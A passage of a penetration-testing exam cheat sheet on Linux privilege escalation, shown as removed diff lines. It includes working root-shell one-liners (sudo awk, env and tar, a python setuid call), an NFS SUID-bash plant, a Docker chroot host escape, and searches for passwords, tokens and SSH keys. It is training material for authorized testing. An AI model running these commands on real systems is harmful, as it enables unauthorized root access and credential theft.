-sudo awk 'BEGIN {system("/bin/bash")}'
-# ONLY if sudo -l shows env:
-sudo env /bin/bash
-# ONLY if sudo -l shows tar:
-sudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/bash
-</code></pre>
-<h3>Sudo CVE references</h3>
-<ul>
-<li><strong>CVE-2021-3156 --- Baron Samedit:</strong> verify exact sudo
-version/package patch level.</li>
-<li><strong>CVE-2019-14287:</strong> sudo before 1.8.28. Only relevant when the
-sudoers runas specification excludes root, e.g. <code>ALL=(ALL,!root)</code> — then
-<code>sudo -u #-1 id</code> (or <code>sudo -u #4294967295 id</code>) runs as root (uid -1
-wraps to 0). Check: <code>sudo -l</code> must show a runas list containing
-<code>!root</code>; if it shows plain <code>(ALL)</code> or <code>(root)</code>, this CVE does
-not apply. Harmless test first: <code>sudo -u #-1 id</code>.</li>
-</ul>
-<p>Do not use upstream version strings alone; distro backports matter.</p>
-</details>
-<details id="ref-12-14-suid-sgid-binaries">
-<summary>9.14 SUID / SGID Binaries</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when find shows SUID/SGID binaries beyond the distro defaults.</p><p><b>Needs:</b> the binary list compared against GTFOBins entries.</p><p><b>If it fails:</b> If it fails, the binary drops privileges or is a default; move to capabilities and cron.</p></div>
-<blockquote>
-<p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ FIRST CHOICE · <code>[REQ:LOCAL_SHELL]</code></p>
-</blockquote>
-<p><code>[LINUX:SUID]</code></p>
-<pre class="ref-code"><code class="language-bash"># ONE full scan (the old block ran three full-disk traversals for one result —
-# /6000 already covers both -4000 and -2000). Save it, then derive the lists:
-find / -perm /6000 -type f -ls 2&gt;/dev/null | tee /tmp/suid-sgid.txt
-awk '$3 ~ /^-rws/' /tmp/suid-sgid.txt   # SUID-only, derived from the one scan (mode is field 3 of find -ls)
-awk '$3 ~ /^.{6}[sS]/' /tmp/suid-sgid.txt   # SGID-only, derived from the one scan (setgid bit is char 7)
-# Triage: distro-default locations and custom locations SEPARATELY — the old
-# filter `grep -v -E ' /(usr/bin|bin)/'` also matched /usr/local/bin/ (it
-# contains /bin/) and hid exactly the custom binaries you most want to see:
-find /usr/bin /bin /usr/sbin /sbin -perm /6000 -type f -ls 2&gt;/dev/null
-find /opt /usr/local /home /srv /var/www -perm /6000 -type f -ls 2&gt;/dev/null   # custom first
-</code></pre>
-<p>For every unusual/custom binary:</p>
-<pre class="ref-code"><code class="language-bash">ls -la /path/to/binary
-file /path/to/binary
-strings /path/to/binary
-# Prefer readelf for NEEDED/RPATH — ldd invokes the loader, and for a setuid
-# binary the loader ignores LD_* and may refuse or give incomplete output.
-readelf -d /path/to/binary
-ldd /path/to/binary   # last, not first: output on a setuid binary may be incomplete
-# NOTE: strace/ltrace on a setuid binary is refused by the kernel for a
-# low-priv user (privileges are dropped / tracing is blocked). Use strings,
-# file, ldd and readelf first; trace only a non-setuid wrapper, or run as
-# the same UID where permitted — never assume a trace will work on SUID.
-</code></pre>
-<p>Ask:</p>
-<pre class="ref-code"><code class="language-text">Does it execute another program without an absolute path?
-Does it load a writable library?
-Does it read a writable config?
-Does it follow attacker-controlled symlinks?
-Does it use predictable temporary files?
-Does it parse attacker-controlled input?
-</code></pre>
-<p>Reference: <a data-pre-exam-only href="https://gtfobins.github.io/" target="_blank" rel="noopener noreferrer">https://gtfobins.github.io/ ↗</a></p>
-</details>
-<details id="ref-12-15-writable-files-directories-ownership">
-<summary>9.15 Writable Files, Directories &amp; Ownership</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when root-owned scripts, configs, or directories are writable by your user.</p><p><b>Needs:</b> proof of writability and who executes or reads the file.</p><p><b>If it fails:</b> If it fails, check ownership of parent directories; write access alone is not execution.</p></div>
-<p><code>[LINUX:WRITABLE]</code></p>
-<pre class="ref-code"><code class="language-bash"># Scope the expensive pass first (named directories), then the full scan bounded:
-find /etc /opt /usr/local /var/www /var/backups -writable -ls 2&gt;/dev/null
-find / -xdev -writable -type f 2&gt;/dev/null | sort | head -n 200
-find / -xdev -writable -type d 2&gt;/dev/null | sort | head -n 200  # sort first — unsorted head hides files by traversal order
-# -xdev keeps the scan off /proc, /sys and NFS mounts; head bounds the output.
-
-# `ls -la` cannot prove writability: /etc/shadow is unreadable low-priv (so ls
-# errors), mode bits ignore ACLs, and the question is whether *you* can write.
-# Test each file directly instead:
-test -w /etc/passwd &amp;&amp; echo WRITABLE-passwd || echo "not writable: /etc/passwd"
-test -w /etc/shadow &amp;&amp; echo WRITABLE-shadow || echo "not writable: /etc/shadow"
-test -w /etc/sudoers &amp;&amp; echo WRITABLE-sudoers || echo "not writable: /etc/sudoers"
-namei -l /etc/passwd   # full path permission chain, for the same question
-</code></pre>
-<p>Prioritize:</p>
-<pre class="ref-code"><code class="language-text">/etc/passwd
-/etc/shadow
-/etc/sudoers
-/etc/sudoers.d/*
-/etc/cron*
-/etc/systemd/*
-/etc/init.d/*
-/opt/*
-/usr/local/*
-/var/www/*
-root-owned scripts
-root-owned configuration
-service EnvironmentFile
-</code></pre>
-<h3>File ownership decision tree</h3>
-<pre class="ref-code"><code class="language-text">ROOT EXECUTES FILE
-       |
-       +-- Can I modify the file?
-       |       +-- YES → direct execution path
-       |
-       +-- Can I modify its parent directory?
-       |       +-- YES → replacement/symlink/path attack
-       |
-       +-- Does it load another object?
-       |       +-- YES → library/config/module hijack
-       |
-       +-- Does it create/use a predictable temporary file?
-               +-- YES → symlink/TOCTOU investigation
-</code></pre>
-</details>
-<details id="ref-12-16-cron-timers-scheduled-jobs">
-<summary>9.16 Cron, Timers &amp; Scheduled Jobs</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when cron jobs or timers run scripts you can influence.</p><p><b>Needs:</b> job schedule, owner, and the script path permissions.</p><p><b>If it fails:</b> If it fails, wait one cycle and check logs; the job may run as your user, not root.</p></div>
-<blockquote>
-<p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ FIRST CHOICE when privileged dependency is writable · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p>
-</blockquote>
-<p><code>[LINUX:CRON]</code></p>
-<pre class="ref-code"><code class="language-bash">cat /etc/crontab
-ls -la /etc/cron.d
-ls -la /etc/cron.daily
-ls -la /etc/cron.hourly
-ls -la /etc/cron.weekly
-crontab -l 2&gt;/dev/null
-# crontab -l covers only the CURRENT user. Per-user crontabs live here too:
-ls -la /var/spool/cron/crontabs/ 2&gt;/dev/null
-ls -la /var/spool/cron/ 2&gt;/dev/null
-</code></pre>
-<p>Use pspy — observe the trigger cadence before touching anything:</p>
-<pre class="ref-code"><code class="language-bash"># Absolute path — 9.12 downloaded it as /tmp/pspy (not ./pspy64), and the
-# cwd here may not be /tmp. Check it exists first:
-ls -l /tmp/pspy* 2&gt;/dev/null || echo "pspy not downloaded — do 9.12 first"
-/tmp/pspy -pf -i 1000
-</code></pre>
-<p>For a systemd unit, check its trigger in the same place — do not split the check across sections:</p>
-<pre class="ref-code"><code class="language-bash"># List timers FIRST, then pick the unit name from that output:
-systemctl list-timers --all
-systemctl show &lt;unit-from-list-timers&gt; -p User,ExecStart  # unit name comes from list-timers above — never hard-code cron.service (RHEL uses crond.service; some hosts have no cron unit)
-systemctl show &lt;unit-from-list-timers&gt; -p User,ExecStart
-</code></pre>
-<p>Check:</p>
-<ul>
-<li>[ ] Root-owned script writable</li>
-<li>[ ] Parent directory writable</li>
-<li>[ ] Relative executable</li>
-<li>[ ] Weak PATH</li>
-<li>[ ] Wildcard expansion</li>
-<li>[ ] User-controlled environment</li>
-<li>[ ] Predictable temp file</li>
-<li>[ ] Symlink/TOCTOU</li>
-<li>[ ] Backup/archive command</li>
-</ul>
-<p>Also check systemd timers in <strong>9.19</strong>.</p>
-</details>
-<details id="ref-12-17-path-hijacking">
-<summary>9.17 PATH Hijacking</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when a privileged script calls commands without absolute paths.</p><p><b>Needs:</b> a writable directory early in the PATH the privileged process uses.</p><p><b>Expected output:</b> Look for your planted binary executing in the privileged context.</p><p><b>If it fails:</b> If it fails, the process likely resets PATH; check sudo secure_path and service environment.</p></div>
-<p><code>[LINUX:PATH]</code></p>
-<p>Find relative execution:</p>
-<pre class="ref-code"><code class="language-bash"># `grep -v '/'` removes every string containing a slash — including absolute
-# paths that would PROVE a binary is not relative — and keeps every bare word.
-# Filter to plausible executable names, then resolve each against $PATH:
-strings /path/to/binary | grep -E '^[a-zA-Z0-9_.-]+$' | sort -u
-command -v &lt;candidate&gt;   # YOUR shell's PATH only — the hijack needs the PRIVILEGED process's PATH (cron's, systemd Environment=PATH, or the binary's built-in search): grep -R PATH /etc/crontab /etc/systemd/ 2>/dev/null, or strings the binary for its default PATH
-type &lt;candidate&gt;
-# NOTE: strace on a setuid binary is refused / drops privileges for a
-# low-priv user — use strings first; trace only a non-setuid wrapper
-# where permitted.
-</code></pre>
-<p>Then determine:</p>
-<pre class="ref-code"><code class="language-text">Which executable is resolved?
-Who executes it?
-What PATH is used?
-Can an earlier PATH directory be written?
-Can the privileged process be triggered?
-</code></pre>
-<p>Do not modify PATH blindly; first establish the exact execution context.</p>
-</details>
-<details id="ref-12-18-linux-capabilities">
-<summary>9.18 Linux Capabilities</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when getcap shows binaries with cap_setuid, cap_dac_override, or similar.</p><p><b>Needs:</b> capability list and a GTFOBins-style abuse for that binary.</p><p><b>Expected output:</b> Look for a root shell or file read through the capability, proven by id.</p><p><b>If it fails:</b> If it fails, the capability may be in the permitted set only; check effective flags.</p></div>
-<blockquote>
-<p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ FIRST CHOICE when capability semantics match · <code>[REQ:LOCAL_SHELL]</code></p>
-</blockquote>
-<p><code>[LINUX:CAPABILITIES]</code></p>
-<pre class="ref-code"><code class="language-bash"># Scope first (named directories) — the full scan traverses every mount and
-# takes minutes before any capability is shown:
-getcap -r /usr/bin /bin /usr/sbin /opt /usr/local 2&gt;/dev/null
-capsh --print
-cat /proc/self/status | grep Cap
-# Full scan only afterwards, in the background:
-#   getcap -r / 2&gt;/dev/null &gt; /tmp/getcap-all.txt 2&gt;&amp;1 &amp;
-</code></pre>
-<p>Prioritize — cap → what the binary can do with it → minimal validation:</p>
-<table>
-<thead><tr><th>Capability</th><th>What it can mean for THIS binary</th><th>Minimal validation</th></tr></thead>
-<tbody>
-<tr><td><code>cap_setuid</code></td><td>Binary can change UID</td><td>Interpreter (e.g. python3): <code>python3 -c 'import os; os.setuid(0); os.system("id")'</code>. Binary with a shell/help feature: use that feature and check <code>id</code> inside it. Otherwise: no validation available — park it.</td></tr>
-<tr><td><code>cap_dac_read_search</code></td><td>Binary can read protected files/directories</td><td>Point the binary's read/open feature at a protected file it can open (e.g. <code>/etc/shadow</code> via its file argument) and see if content is returned.</td></tr>
-<tr><td><code>cap_dac_override</code></td><td>Binary can bypass file permission checks</td><td>Use the binary's write feature on a root-owned test file in /tmp and check whether the write lands.</td></tr>
-<tr><td><code>cap_fowner</code></td><td>Binary can bypass ownership checks (e.g. chown/chmod)</td><td>Use the binary's chown/chmod feature on a test file you own, then <code>ls -l</code> to confirm the ownership change.</td></tr>
-<tr><td><code>cap_sys_admin</code></td><td>Broad admin operations — inspect the exact binary functionality carefully</td><td>List the binary's actual admin operations (<code>--help</code>, <code>strings</code>) and test ONE harmless one; do not assume root.</td></tr>
-<tr><td><code>cap_sys_ptrace</code></td><td>Binary can inspect/trace privileged processes</td><td>Point the binary's inspect/read feature at a root process's /proc entry and see if it returns data a normal user cannot read.</td></tr>
-<tr><td><code>cap_net_raw</code></td><td>Rarely useful for privesc on its own</td><td>Park unless the binary also has a packet/privileged operation.</td></tr>
-</tbody></table>
-<p>Validate the binary and capability semantics before attempting
-exploitation.</p>
-<p>Reference: <a data-pre-exam-only href="https://gtfobins.github.io/" target="_blank" rel="noopener noreferrer">https://gtfobins.github.io/ ↗</a></p>
-</details>
-<details id="ref-12-19-systemd-services-timers">
-<summary>9.19 Systemd, Services &amp; Timers</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when custom services or timers run writable binaries or scripts.</p><p><b>Needs:</b> unit files, ExecStart paths, and their permissions.</p><p><b>Expected output:</b> Look for a service you can modify or restart into your code as root.</p><p><b>If it fails:</b> If it fails, you may lack restart rights; check polkit and timer triggers instead.</p></div>
-<blockquote>
-<p>✅ <strong>EXAM-COMPATIBLE</strong> · ✓ FIRST CHOICE when privileged dependency is writable · <code>[REQ:LOCAL_SHELL] [REQ:WRITE_ACCESS] [REQ:TRIGGER]</code></p>
-</blockquote>
-<p><code>[LINUX:SYSTEMD]</code></p>
-<pre class="ref-code"><code class="language-bash">systemctl list-units --type=service --state=running
-systemctl list-timers --all
-# Writable units FIRST (before the unfiltered dump below) — the finding is here:
-find /etc/systemd /lib/systemd /usr/lib/systemd /run/systemd/system /etc/systemd/user /root/.config/systemd/user -writable -ls 2&gt;/dev/null  # NOT ~/.config — your own units are not a privesc
-systemctl list-unit-files --state=enabled
-systemctl cat &lt;unit-from-list-timers&gt;  # unit name comes from list-timers — never hard-code cron.service
-systemctl status &lt;unit-from-list-timers&gt;
-# Trigger validation — same commands as in 9.16; keep them together:
-systemctl show &lt;unit-from-list-timers&gt; -p User,ExecStart
-ls -l /tmp/pspy* 2&gt;/dev/null &amp;&amp; /tmp/pspy -pf -i 1000
-</code></pre>
-<p>Check:</p>
-<ul>
-<li>[ ] Writable unit file</li>
-<li>[ ] Writable <code>ExecStart</code> target</li>
-<li>[ ] Writable <code>EnvironmentFile</code></li>
-<li>[ ] Writable <code>WorkingDirectory</code></li>
-<li>[ ] Relative executable</li>
-<li>[ ] Writable script/binary</li>
-<li>[ ] Writable parent directory</li>
-<li>[ ] Timer executes attacker-controlled content</li>
-<li>[ ] Service restart/start permissions</li>
-</ul>
-<p>Writable-unit search (including user units and runtime units) is at the top of this section — <code>find /etc/systemd /lib/systemd /usr/lib/systemd /run/systemd/system /etc/systemd/user ~/.config/systemd/user -writable</code>. User units (<code>/root/.config/systemd/user/</code>, <code>/etc/systemd/user/</code>) and runtime units (<code>/run/systemd/system/</code>) are searched there too; a writable unit in YOUR OWN <code>~/.config/systemd/user/</code> is not a privesc.</p>
-</details>
-<details id="ref-12-20-nfs-rpc-network-filesystems">
-<summary>9.20 NFS / RPC / Network Filesystems</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when NFS exports or RPC services are reachable and exports look permissive.</p><p><b>Needs:</b> export list and no_root_squash or writable share evidence.</p></div>
-<p><code>[LINUX:NFS]</code></p>
-<pre class="ref-code"><code class="language-bash"># $TARGET_HOST = the NFS server IP (from the enumeration notes — the host that
-# exports the share, not the host you are escalating on):
-export TARGET_HOST='<nfs-server-ip>'
-cat /etc/exports 2&gt;/dev/null
-showmount -e "$TARGET_HOST"
-rpcinfo -p "$TARGET_HOST"
-mount
-findmnt
-</code></pre>
-<p>Look for:</p>
-<pre class="ref-code"><code class="language-text">no_root_squash
-rw
-insecure
-writable exports
-unexpected mounts
-</code></pre>
-<p>If a writable export exists, determine whether the trust model permits
-creation/modification of a privileged file.</p>
-<pre class="ref-code"><code class="language-bash"># Gate: only if the export is rw + no_root_squash (or equivalent) AND
-# reachable from a client you control. Validate, then roll back.
-mkdir -p /tmp/mnt
-# vers=3 first; if the server offers only v4, this fails — retry with vers=4:
-mount -t nfs -o vers=3 "$TARGET_HOST":/export /tmp/mnt || mount -t nfs -o vers=4 "$TARGET_HOST":/export /tmp/mnt
-findmnt -o OPTIONS /tmp/mnt  # nosuid/noexec blocks the SUID bash below — remount or park it if set
-cp /bin/bash /tmp/mnt/bash
-chmod +s /tmp/mnt/bash
-/tmp/mnt/bash -p
-id
-# Rollback — FIRST leave the SUID bash and the mount, or umount fails "target
-# is busy" and the planted SUID bash is left on the export:
-exit
-cd /
-rm -f /tmp/mnt/bash
-umount /tmp/mnt
-mount | grep /tmp/mnt || echo "unmounted"
-</code></pre>
-</details>
-<details id="ref-12-21-ssh-credentials-secrets">
-<summary>9.21 SSH, Credentials &amp; Secrets</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when home directories, backups, or configs may hold keys and passwords.</p><p><b>Needs:</b> read access to the locations and a list of users to test against.</p><p><b>If it fails:</b> If it fails, keys may be passphrase-protected; crack offline or hunt config passwords.</p></div>
-<p><code>[LINUX:CREDS]</code></p>
-<pre class="ref-code"><code class="language-bash"># Scope to readable paths first at depth 4; /root is unreadable low-priv (its
-# permission errors are expected — ignore them) and keys also live in /etc, /srv,
-# /opt and /var/www, which the old depth-3 /home /root scan missed:
-find /home /opt /var/www /etc/ssh -maxdepth 4 -type f \( \
-  -name 'id_*' -o \
-  -name 'authorized_keys' -o \
-  -name '*.pem' -o \
-  -name '*.key' -o \
-  -name '.bash_history' -o \
-  -name '.zsh_history' \
-\) -ls 2&gt;/dev/null
-find /root -maxdepth 3 -type f -name 'id_*' 2&gt;/dev/null   # expect Permission denied — ignore it
-</code></pre>
-<p>Search application/config locations — scope the grep so it cannot hang or drown you in <code>/proc</code>/<code>/sys</code> noise:</p>
-<pre class="ref-code"><code class="language-bash"># Find likely secret files first, then grep only those locations:
-find /home /opt /var/www -type f \( -name '*.env' -o -name '*.conf' -o -name '*.ini' -o -name '*.pem' -o -name '*.key' \) -readable 2&gt;/dev/null | head -n 100
-grep -RniE --binary-files=without-match --exclude-dir={proc,sys,dev} 'password|passwd|secret|token|api[_-]?key|private[_-]?key' \
-  /home /opt /var/www 2&gt;/dev/null | sort -u | head -n 100
-# head -n 100 keeps the FIRST 100 matches in filesystem order — one noisy file
-# can hide the real secret. Sort/dedupe by file first (above), and grep the
-# secret-file list from the find above file-by-file instead of re-walking:
-#   while IFS= read -r f; do grep -niE 'password|secret|token' "$f" 2&gt;/dev/null; done &lt; /tmp/secret-files.txt
-</code></pre>
-<p>Check:</p>
-<pre class="ref-code"><code class="language-text">~/.ssh/
-~/.aws/
-~/.config/
-~/.docker/
-.git/config
-.env
-backup archives
-database configuration
-CI/CD configuration
-shell history
-</code></pre>
-</details>
-<details id="ref-12-22-processes-proc-ipc-secrets-in-memory">
-<summary>9.22 Processes, /proc, IPC &amp; Secrets in Memory</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when privileged processes run and their command lines or memory may leak secrets.</p><p><b>Needs:</b> process list with owners and readable /proc entries.</p><p><b>If it fails:</b> If it fails, hidepid or ptrace scope is blocking you; pivot to files and configs.</p></div>
-<p><code>[LINUX:PROCESSES]</code></p>
-<pre class="ref-code"><code class="language-bash"># Baseline ps/ss already ran in 9.11 — not repeated here; this section adds
-# only the /proc inspection below.
-# cmdline and environ are NUL-separated: plain `cat` prints one long glued
-# string. Use tr to restore the separators:
-tr '\0' ' ' &lt; /proc/&lt;PID&gt;/cmdline; echo
-tr '\0' '\n' &lt; /proc/&lt;PID&gt;/environ 2&gt;/dev/null
-# environ is only readable for same-UID processes — an empty result for a root
-# process is expected, not a finding.
-cat /proc/&lt;PID&gt;/status
-ls -la /proc/&lt;PID&gt;/fd 2&gt;/dev/null
-</code></pre>
-<p>Investigate:</p>
-<ul>
-<li>[ ] Root process uses writable script</li>
-<li>[ ] Credentials in arguments</li>
-<li>[ ] Secrets in environment</li>
-<li>[ ] Debug endpoints</li>
-<li>[ ] UNIX sockets</li>
-<li>[ ] D-Bus services</li>
-<li>[ ] Shared temp files</li>
-</ul>
-</details>
-<details id="ref-12-23-d-bus-polkit-packagekit">
-<summary>9.23 D-Bus, Polkit &amp; PackageKit</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when polkit rules or PackageKit look permissive for your user.</p><p><b>Expected output:</b> Look for actions your user can trigger without admin auth, proven by pkcheck or logs.</p><p><b>If it fails:</b> If it fails, the rule requires admin auth; note it and return to sudo/SUID routes.</p></div>
-<p><code>[LINUX:POLKIT]</code></p>
-<pre class="ref-code"><code class="language-bash">busctl --system list 2&gt;/dev/null
-# busctl list dumps EVERY system service — filter for the privileged-action question:
-busctl --system list 2&gt;/dev/null | grep -i -E 'polkit|packagekit'
-pkaction --verbose 2&gt;/dev/null | grep -A2 -i -E 'auth_admin|auth_self'
-systemctl status polkit 2&gt;/dev/null
-systemctl status packagekit 2&gt;/dev/null
-pkcheck --version 2&gt;/dev/null
-</code></pre>
-<p>Check:</p>
-<ul>
-<li>[ ] PackageKit installed</li>
-<li>[ ] Exact PackageKit version</li>
-<li>[ ] Polkit installed</li>
-<li>[ ] Exposed privileged D-Bus actions</li>
-<li>[ ] Current user can invoke relevant actions</li>
-<li>[ ] Exact CVE prerequisites satisfied</li>
-</ul>
-<h3>2026 CVE</h3>
-<p><strong>CVE-2026-41651 --- PackageKit:</strong> NVD describes a TOCTOU issue in
-PackageKit 1.0.2 through 1.3.4 that can allow an unprivileged local user
-to install packages as root; patched in 1.3.5.</p>
-<p>Reference: <a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-41651" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-41651 ↗</a></p>
-</details>
-<details id="ref-12-24-snap-apparmor-security-frameworks">
-<summary>9.24 Snap, AppArmor &amp; Security Frameworks</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when snap, AppArmor, or similar frameworks are present and possibly misconfigured.</p><p><b>Needs:</b> framework state and any profiles or interfaces granted to your user.</p><p><b>If it fails:</b> If it fails, the profile is enforcing correctly; do not fight it, find another vector.</p></div>
-<p><code>[LINUX:SNAP]</code></p>
-<pre class="ref-code"><code class="language-bash">snap version 2&gt;/dev/null
-snap list 2&gt;/dev/null
-aa-status 2&gt;/dev/null
-getenforce 2&gt;/dev/null
-sestatus 2&gt;/dev/null
-</code></pre>
-<h3>2026 Snapd CVEs to triage</h3>
-<p><b>Verified 30 Nov 2026 against Ubuntu security notices / NVD (Qualys advisory, 17 Mar 2026 for the 2.75 row; USN-8579-1, 21 Jul 2026 for the 2.76.1 rows).</b> Fixed versions are given as upstream / Ubuntu package. Gate every row with <code>snap version</code> first — if snapd is not installed or already patched, park the row.</p>
-<ul>
-<li><strong>CVE-2026-3888:</strong> snap-confine + systemd-tmpfiles race — <code>/tmp/.snap</code> deleted after 10–30 days, recreated by a local user, then trusted by snap-confine as root. CVSS 7.8 · disclosed 17 Mar 2026. Fixed: snapd 2.75 upstream / 2.73+ubuntu24.04.2.</li>
-<li><strong>CVE-2026-8933:</strong> snap-confine LPE (CWE-250) — affects <b>only set-capabilities installs</b>, not setuid-root ones. CVSS 7.8 · published 21 Jul 2026 (USN-8579-1). Fixed: snapd 2.76.1 upstream / 2.76+ubuntu24.04.1. Gate: <code>getcap $(command -v snap-confine)</code> — empty output (setuid-root) = not affected by this CVE.</li>
-<li><strong>CVE-2026-15226:</strong> snap-confine seccomp template lets a snap create setuid binaries — confined root escapes to unconfined root (sandbox escape, not direct host root). CVSS 8.4 · published 21 Jul 2026 (USN-8579-1). Fixed: snapd 2.76.1 / 2.76+ubuntu24.04.1.</li>
-</ul>
-<p>References:</p>
-<ul>
-<li><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-3888" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-3888 ↗</a></li>
-<li><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-8933" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-8933 ↗</a></li>
-<li><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-15226" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-15226 ↗</a></li>
-</ul>
-</details>
-<details id="ref-12-25-containers-docker-lxc-lxd">
-<summary>9.25 Containers, Docker, LXC &amp; LXD</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when you are in a container or the docker/lxd group or socket is reachable.</p><p><b>Needs:</b> proof of container context, socket access, or group membership.</p><p><b>Expected output:</b> Look for host filesystem access or a privileged container you can start.</p><p><b>If it fails:</b> If it fails, check socket permissions and whether the container is actually privileged.</p></div>
-<blockquote>
-<p>✅ <strong>EXAM-COMPATIBLE MANUAL PATH</strong> · △ validate actual host-resource control · <code>[REQ:LOCAL_SHELL]</code></p>
-</blockquote>
-<p><code>[LINUX:CONTAINER]</code></p>
-<pre class="ref-code"><code class="language-bash">ls -la /.dockerenv 2&gt;/dev/null
-cat /proc/1/cgroup
-systemd-detect-virt 2&gt;/dev/null
-docker version 2&gt;/dev/null
-docker ps 2&gt;/dev/null
-ls -la /var/run/docker.sock 2&gt;/dev/null
-id
-</code></pre>
-<p>Check:</p>
-<pre class="ref-code"><code class="language-text">docker group
-docker.sock permissions
-privileged container
-host PID namespace
-host filesystem mounts
-CAP_SYS_ADMIN
-CAP_SYS_PTRACE
-device access
-LXC/LXD group membership
-</code></pre>
-<p>Key question:</p>
-<blockquote>
-<p><strong>What host resources does this container identity control?</strong></p>
-</blockquote>
-<pre class="ref-code"><code class="language-bash"># Gate: escape ONLY if the socket/group is actually usable by this
-# identity (docker ps above must succeed, or /var/run/docker.sock
-# must be writable / you must be in the docker group).
-# No -it: a non-interactive reverse shell has no TTY, so -it fails. /bin/sh
-# exists in alpine; /bin/bash may not. Check the image exists first — if
-# alpine was never pulled, Docker tries to pull it (fails offline, wastes time):
-docker images | grep -w alpine || docker pull alpine
-docker run --rm -v /:/host alpine chroot /host /bin/sh
-# Privileged-container alternative — use it ONLY if the container is privileged.
-# Determine that FIRST (the checklist above does not decide it for you):
-grep -i cap /proc/self/status
-docker inspect --format '{{.HostConfig.Privileged}}' "$(hostname)" 2&gt;/dev/null
-# Only if that prints true:
-docker run --rm --privileged -v /:/host alpine chroot /host /bin/sh
-# Validate inside: id; ls /host/root — if you cannot read host root, stop.
-</code></pre>
-</details>
-<details id="ref-12-26-wildcards-symlinks-toctou">
-<summary>9.26 Wildcards, Symlinks &amp; TOCTOU</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when privileged jobs expand wildcards or follow symlinks in writable directories.</p><p><b>Needs:</b> the job command line and a writable directory it operates in.</p><p><b>Expected output:</b> Look for your crafted filename or symlink being acted on by the privileged job.</p><p><b>If it fails:</b> If it fails, the tool may use -- or absolute paths; read the exact invocation again.</p></div>
-<p><code>[LINUX:TOCTOU]</code></p>
-<h3>Wildcards</h3>
-<pre class="ref-code"><code class="language-text">Privileged command
-      ↓
-Shell expands *
-      ↓
-Attacker can create option-like filename?
-      ↓
-Program interprets it as an option?
-</code></pre>
-<p>Inspect:</p>
-<pre class="ref-code"><code class="language-text">tar
-rsync
-cp
-mv
-chown
-chmod
-zip
-7z
-git
-find
-</code></pre>
-<p>Discovery commands — one per pattern (run these; the diagrams above are not commands):</p>
-<pre class="ref-code"><code class="language-bash"># Wildcard: find privileged invocations that expand `*` in a controlled dir:
-grep -R '\*' /etc/cron* /etc/crontab /etc/systemd /usr/local/bin 2&gt;/dev/null | head -n 50
-# Symlink / predictable temp file: list world-writable temp dirs and their contents:
-ls -la /tmp /var/tmp | head -n 50
-find /tmp /var/tmp -maxdepth 2 -type l -ls 2&gt;/dev/null | head -n 50
-# TOCTOU / cadence: watch what the privileged job actually runs and when:
-ls -l /tmp/pspy* 2&gt;/dev/null &amp;&amp; /tmp/pspy -pf -i 1000
-# Then match each finding to the privileged command that consumes it (cron in
-# 9.16, systemd in 9.19) before assuming a wildcard/symlink/TOCTOU path.</code></pre>
-<h3>Symlink</h3>
-<pre class="ref-code"><code class="language-text">Privileged process
-      ↓
-Predictable path
-      ↓
-Attacker controls parent/file
-      ↓
-Can symlink redirect target?
-</code></pre>
-<h3>TOCTOU</h3>
-<pre class="ref-code"><code class="language-text">check()
-   ↓
-time gap
-   ↓
-use()
-</code></pre>
-<p>If the attacker can change the object between check and use, investigate
-a race condition.</p>
-</details>
-<details id="ref-12-27-application-language-plugin-hijacking">
-<summary>9.27 Application / Language / Plugin Hijacking</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when privileged apps load plugins, libraries, or modules from writable paths.</p><p><b>Needs:</b> load path evidence and write access to a searched location.</p><p><b>If it fails:</b> If it fails, the app likely uses absolute or signed paths; verify with strace-style evidence.</p></div>
-<p><code>[LINUX:PLUGIN]</code></p>
-<p>Check:</p>
-<pre class="ref-code"><code class="language-bash">env | sort
-echo "$PATH"
-# Scope first (named directories, -xdev); the full-filesystem scans are slow/noisy:
-find /etc /opt /usr/local /var/www -name '*.so' -writable 2&gt;/dev/null
-find /etc /opt /usr/local /var/www -writable -type d 2&gt;/dev/null
-# Full scans only afterwards, bounded:
-find / -xdev -name '*.so' -writable 2&gt;/dev/null | head -n 100
-find / -xdev -writable -type d 2&gt;/dev/null | head -n 100
-</code></pre>
-<p>Look for:</p>
-<pre class="ref-code"><code class="language-text">LD_PRELOAD            # IGNORED for setuid binaries (secure-execution mode) — only useful
-LD_LIBRARY_PATH       # for non-setuid privileged processes, or sudo env_keep cases (see 9.13)
-RPATH
-RUNPATH
-PYTHONPATH
-PERL5LIB
-RUBYLIB
-Node module paths
-Java classpath
-plugin directories
-application-specific module loaders
-</code></pre>
-<p><strong>Do not list <code>LD_PRELOAD</code>/<code>LD_LIBRARY_PATH</code> as a hijack vector for a SUID target:</strong> the loader ignores them for setuid binaries. They matter only for a non-setuid privileged process or where sudo preserves them via <code>env_keep</code> (see 9.13).</p>
-<p>ELF:</p>
-<pre class="ref-code"><code class="language-bash">readelf -d /path/to/binary | grep -E 'RPATH|RUNPATH|NEEDED'
-ldd /path/to/binary
-</code></pre>
-</details>
